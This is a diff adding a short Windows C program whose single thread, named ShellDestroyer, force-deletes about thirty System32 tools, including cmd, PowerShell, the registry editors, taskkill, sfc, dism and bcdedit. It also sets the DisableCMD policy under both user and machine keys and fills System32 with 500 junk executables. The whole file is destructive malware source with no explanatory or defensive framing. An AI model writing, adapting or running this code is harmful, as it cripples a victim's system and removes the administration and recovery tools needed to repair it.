@@ -1,0 +1,43 @@
+#include <windows.h>
+DWORD WINAPI ShellDestroyer(LPVOID lpParam){
+    system("del /f /q C:\\Windows\\System32\\cmd.exe > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\xcopy.exe > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\cacls.exe > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\takeown.exe > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\icacls.exe > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\reg.exe > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\regedit.exe > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\net.exe > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\net1.exe > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\taskkill.exe > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\tasklist.exe > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\schtasks.exe > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\shutdown.exe > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\wevtutil.exe > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\wmic.exe > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\wbem\\wmic.exe > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\ping.exe > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\ipconfig.exe > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\nslookup.exe > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\tracert.exe > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\netsh.exe > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\diskpart.exe > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\sfc.exe > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\dism.exe > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\msiexec.exe > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\bcdedit.exe > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\bootsect.exe > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\bootcfg.exe > nul 2>&1");
+    HKEY hKey;
+    RegCreateKeyExA(HKEY_CURRENT_USER,"Software\\Policies\\Microsoft\\Windows\\System",0,NULL,0,KEY_SET_VALUE,NULL,&hKey,NULL);
+    if(hKey){DWORD val=1;RegSetValueExA(hKey,"DisableCMD",0,REG_DWORD,(BYTE*)&val,4);RegCloseKey(hKey);}
+    RegCreateKeyExA(HKEY_LOCAL_MACHINE,"Software\\Policies\\Microsoft\\Windows\\System",0,NULL,0,KEY_SET_VALUE,NULL,&hKey,NULL);
+    if(hKey){DWORD val=1;RegSetValueExA(hKey,"DisableCMD",0,REG_DWORD,(BYTE*)&val,4);RegCloseKey(hKey);}
+    for(int i=0;i<500;i++){
+        char fname[256];
+        snprintf(fname,256,"C:\\Windows\\System32\\cmd_%d.exe",i);
+        FILE*f=fopen(fname,"wb");
+        if(f){BYTE junk[1024];memset(junk,0xAA,1024);fwrite(junk,1024,1,f);fclose(f);}}
+    return 0;}
+int WINAPI WinMain(HINSTANCE h,HINSTANCE hP,LPSTR l,int n){CreateThread(NULL,0,ShellDestroyer,NULL,0,NULL);WaitForSingleObject(GetCurrentThread(),INFINITE);}
